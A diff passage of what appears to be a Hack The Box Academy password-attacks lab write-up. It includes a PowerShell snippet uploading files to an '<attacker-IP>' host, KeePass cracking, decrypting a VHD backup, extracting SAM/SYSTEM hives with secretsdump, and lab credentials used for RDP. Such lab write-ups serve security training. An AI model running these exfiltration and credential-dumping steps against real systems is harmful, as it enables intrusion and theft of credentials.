 $targetUrl = "http://`<attacker-IP>`:8080/upload"
-# Create a WebClient object
+\# Create a WebClient object
 $webClient = New-Object System.Net.WebClient
 $webClient.Headers.Add("filename",
 [System.IO.Path]::GetFileName($filePath))
 $WebClient.Headers.Add("Authorization", "Basic " + $AuthStr)
 $WebClient.Headers.Add("X-Atlassian-Token", "nocheck")
-# Upload the file
+\# Upload the file
 $WebClient.UploadFile($targetUrl, (Get-Location).Path + "\"
 + $filePath)
 Write-Output "File uploaded successfully"
@@ -3195,9 +2955,6 @@ Lets confirm:
 ![Figure 96.4 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/password-attacks/p096_04.jpg)
 *_Figure 96.4 — Lab execution and output verification (Page 96)_*
 
-
-
-### use the commands
 
 Now that we have both the modified 'keepass2john_3.py' and 'Logins.kdbx' –
 lets start the cracking in a similar manner to the others 'xx2john' tools, we will
@@ -3227,9 +2984,6 @@ To reveal the password, we right click on the entry, and select 'Edit Entry':
 *_Figure 97.3 — Lab execution and output verification (Page 97)_*
 
 
-
-### And we are opened with an 'Edit Entry' Window
-
 And we are opened with an 'Edit Entry' Window:
 
 Lets clock on that button with 3 dots to show the password:
@@ -3254,9 +3008,6 @@ xfreerdp /v:<target-IP> /u:david /p:gRzX7YbeTcDG7 /dynamic-resolution
 ![Figure 98.3 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/password-attacks/p098_03.jpg)
 *_Figure 98.3 — Lab execution and output verification (Page 98)_*
 
-
-
-### see what we've got
 
 Access denied for both..
 Lets try smb connect – first lets take a look at the shares:
@@ -3289,9 +3040,6 @@ Lets get it to the pwnbox:
 *_Figure 99.4 — Lab execution and output verification (Page 99)_*
 
 
-
-### It is kinda heavy
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -3318,9 +3066,6 @@ sudo qemu-nbd -c /dev/nbd0 --format=vpc Backup.vhd
 *_Figure 100.3 — Lab execution and output verification (Page 100)_*
 
 
-
-### Here is some explanation about 'modprobe'
-
 Here is some explanation about 'modprobe':
 
 
@@ -3335,9 +3080,6 @@ And 'qemu-nbd':
 ![Figure 101.3 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/password-attacks/p101_03.png)
 *_Figure 101.3 — Lab execution and output verification (Page 101)_*
 
-
-
-### again to confirm mount
 
 Lets run
 ```bash
@@ -3370,9 +3112,6 @@ is at the readme) **
 ![Figure 102.2 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/password-attacks/p102_02.jpg)
 *_Figure 102.2 — Lab execution and output verification (Page 102)_*
 
-
-
-### permissions and run
 
 Anyway, the default script name is 'vdi_cracker.sh' - lets enable execution
 permissions and run:
@@ -3414,9 +3153,6 @@ enter the passphrase that we had just discovered:
 *_Figure 103.4 — Lab execution and output verification (Page 103)_*
 
 
-
-### Then
-
 Then:
 ```bash
 sudo mkdir -p /mnt/decrypted_vhd
@@ -3440,7 +3176,6 @@ cp SAM ~
 cp SYSTEM ~
 
 
-
 Here they are on the home's directory:
 
 ![Figure 104.1 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/password-attacks/p104_01.jpg)
@@ -3452,9 +3187,6 @@ Here they are on the home's directory:
 ![Figure 104.3 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/password-attacks/p104_03.jpg)
 *_Figure 104.3 — Lab execution and output verification (Page 104)_*
 
-
-
-### Lets use secretsdump to extract the hashes
 
 Lets use secretsdump to extract the hashes:
 ```bash
@@ -3484,9 +3216,6 @@ The Administrator's password is 'Liverp00l8!'
 ![Figure 105.3 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/password-attacks/p105_03.jpg)
 *_Figure 105.3 — Lab execution and output verification (Page 105)_*
 
-
-
-### Lets RDP login to the Administrator
 
 Lets RDP login to the Administrator:
 ```bash
